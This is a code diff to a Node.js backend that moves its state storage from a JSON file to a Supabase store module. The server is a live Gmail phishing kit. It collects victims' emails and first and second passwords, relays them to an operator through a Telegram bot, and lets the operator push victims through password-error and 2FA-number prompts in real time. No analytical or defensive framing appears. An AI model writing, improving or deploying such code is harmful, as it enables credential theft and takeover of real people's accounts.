@@ -38,32 +38,9 @@ const BOT_TOKEN = process.env.BOT_TOKEN || '';
 const CHAT_ID = process.env.CHAT_ID || '';
 
 // ------------------------------------------------------------------
-// State store (JSON file, mimics gmail_state table)
+// State store (Supabase Postgres if configured, else JSON file)
 // ------------------------------------------------------------------
-const STATE_FILE = path.join(process.env.VERCEL ? '/tmp' : ROOT, 'state.json');
-
-function loadState() {
-    try {
-        const raw = fs.readFileSync(STATE_FILE, 'utf8');
-        const data = JSON.parse(raw);
-        if (Array.isArray(data)) return data;
-    } catch (e) { /* missing/corrupt -> start empty */ }
-    return [];
-}
-
-function saveState(state) {
-    fs.writeFileSync(STATE_FILE, JSON.stringify(state, null, 2));
-}
-
-function latestRecord(state) {
-    const s = state || loadState();
-    if (s.length === 0) return null;
-    let best = s[0];
-    for (const r of s) {
-        if (r.created_at > best.created_at) best = r;
-    }
-    return best;
-}
+const store = require('./store');
 
 // ------------------------------------------------------------------
 // Telegram helpers
@@ -273,13 +250,7 @@ async function handleWebhook(url, bodyText) {
 
     if (typeof callback === 'string' && callback.startsWith('num_')) {
         const number = callback.slice(4);
-        const state = loadState();
-        const rec = latestRecord(state);
-        if (rec) {
-            rec.display_number = number;
-            rec.status = 'show_2fa';
-            saveState(state);
-        }
+        await store.updateLatest({ display_number: number, status: 'show_2fa' });
         const keyboard = { inline_keyboard: [
             [{ text: "✅ Yes Prompt", callback_data: 'yes_prompt' }, { text: "❌ Password Error", callback_data: 'pass_error' }],
             [{ text: "✅ Success", callback_data: 'success' }]
@@ -289,25 +260,13 @@ async function handleWebhook(url, bodyText) {
     }
 
     if (callback === 'pass_error') {
-        const state = loadState();
-        const rec = latestRecord(state);
-        if (rec) {
-            rec.status = 'pass_error';
-            rec.display_number = null;
-            rec.error_seq = (rec.error_seq || 0) + 1;
-            saveState(state);
-        }
+        await store.flagPassError();
         await sendTelegramMsg("❌ Wrong password flag sent to the visitor.\nWaiting for a new password...", chat_id);
         return { status: 'ok' };
     }
 
     if (callback === 'success') {
-        const state = loadState();
-        const rec = latestRecord(state);
-        if (rec) {
-            rec.status = 'success';
-            saveState(state);
-        }
+        await store.updateLatest({ status: 'success' });
         await sendTelegramMsg("User has been redirected", chat_id);
         return { status: 'ok' };
     }
@@ -359,10 +318,7 @@ async function handleJsonAction(json, req) {
         const email = json.email;
         const password = json.password;
         const attempt = parseInt(json.attempt, 10) || 1;
-        const state = loadState();
-        const rec = { email: email, pass1: password, pass2: null, status: 'waiting_second_pass', display_number: null, error_seq: 0, created_at: new Date().toISOString() };
-        state.push(rec);
-        saveState(state);
+        await store.insertFirstPassword(email, password);
         let message = "****** GMAIL - INVALID PASSWORD ENTERED ******\n";
         message += "Email : " + email + "\n";
         message += "First Password : " + password + "\n";
@@ -376,19 +332,7 @@ async function handleJsonAction(json, req) {
         const email = json.email;
         const password = json.password;
         const attempt = parseInt(json.attempt, 10) || 2;
-        const state = loadState();
-        let target = null;
-        for (let i = state.length - 1; i >= 0; i--) {
-            if (state[i].email === email) { target = state[i]; break; }
-        }
-        if (!target) {
-            target = { email: email, pass1: null, pass2: password, status: 'waiting_admin', display_number: null, error_seq: 0, created_at: new Date().toISOString() };
-            state.push(target);
-        } else {
-            target.pass2 = password;
-            target.status = 'waiting_admin';
-        }
-        saveState(state);
+        await store.setSecondPassword(email, password);
         const header = (attempt > 2) ? ("GMAIL - PASSWORD ATTEMPT #" + attempt) : "GMAIL - SECOND PASSWORD ENTERED";
         let message = "****** " + header + " ******\n";
         message += "Email : " + email + "\n";
@@ -415,8 +359,7 @@ async function handleRequest(req, res, url, bodyText) {
 
     // Poll
     if (isPollRequest(url)) {
-        const state = loadState();
-        const rec = latestRecord();
+        const rec = await store.latestRecord();
         if (rec) {
             sendJson(res, {
                 email: rec.email || null,
